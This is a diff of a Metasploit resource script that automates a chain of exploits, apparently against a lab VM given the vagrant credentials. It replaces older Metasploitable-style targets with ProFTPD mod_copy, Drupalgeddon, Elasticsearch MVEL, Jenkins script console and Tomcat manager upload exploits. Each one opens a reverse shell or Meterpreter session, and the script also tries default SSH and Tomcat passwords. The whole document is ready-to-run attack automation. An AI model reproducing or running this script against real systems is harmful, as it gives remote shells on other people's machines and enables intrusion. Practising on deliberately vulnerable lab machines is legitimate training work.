@@ -6,50 +6,56 @@ setg ExitOnSession false
 
 echo === 2.6 auxiliary_scanner_ssh_login ===
 use auxiliary/scanner/ssh/ssh_login
-set USERNAME msfadmin
-set PASSWORD msfadmin
+set USERNAME vagrant
+set PASSWORD vagrant
 set STOP_ON_SUCCESS true
 set CreateSession true
 run
 sleep 8
 sessions -l
 
-echo === 2.7 vsftpd_234_backdoor ===
-use exploit/unix/ftp/vsftpd_234_backdoor
-set PAYLOAD cmd/unix/interact
+echo === 2.7 proftpd_modcopy_exec ===
+use exploit/unix/ftp/proftpd_modcopy_exec
+set PAYLOAD cmd/unix/reverse_bash
 set RPORT 21
+set SITEPATH /var/www/html
 run
 sleep 25
 sessions -l
 
-echo === 2.8 samba_usermap_script ===
-use exploit/multi/samba/usermap_script
-set PAYLOAD cmd/unix/reverse
-set RPORT 445
+echo === 2.8 drupal_drupageddon ===
+use exploit/multi/http/drupal_drupageddon
+set PAYLOAD php/meterpreter/reverse_tcp
+set RPORT 80
+set TARGETURI /drupal/
 run
-sleep 25
+sleep 30
 sessions -l
 
-echo === 2.9 unreal_ircd_3281_backdoor ===
-use exploit/unix/irc/unreal_ircd_3281_backdoor
-set PAYLOAD cmd/unix/reverse
-set RPORT 6667
+echo === 2.9 elasticsearch_script_mvel_rce ===
+use exploit/multi/elasticsearch/script_mvel_rce
+set PAYLOAD linux/x86/meterpreter/reverse_tcp
+set RPORT 9200
 run
-sleep 25
+sleep 30
 sessions -l
 
-echo === 2.10 distcc_exec ===
-use exploit/unix/misc/distcc_exec
-set PAYLOAD cmd/unix/reverse
-set RPORT 3632
+echo === 2.10 jenkins_script_console ===
+use exploit/multi/http/jenkins_script_console
+set PAYLOAD linux/x86/meterpreter/reverse_tcp
+set RPORT 8080
+set TARGETURI /
 run
-sleep 25
+sleep 30
 sessions -l
 
-echo === 2.11 java_rmi_server ===
-use exploit/multi/misc/java_rmi_server
+echo === 2.11 tomcat_mgr_upload ===
+use exploit/multi/http/tomcat_mgr_upload
 set PAYLOAD java/meterpreter/reverse_tcp
-set RPORT 1099
+set RPORT 8080
+set TARGETURI /manager
+set HttpUsername tomcat
+set HttpPassword tomcat
 run
 sleep 40
 sessions -l
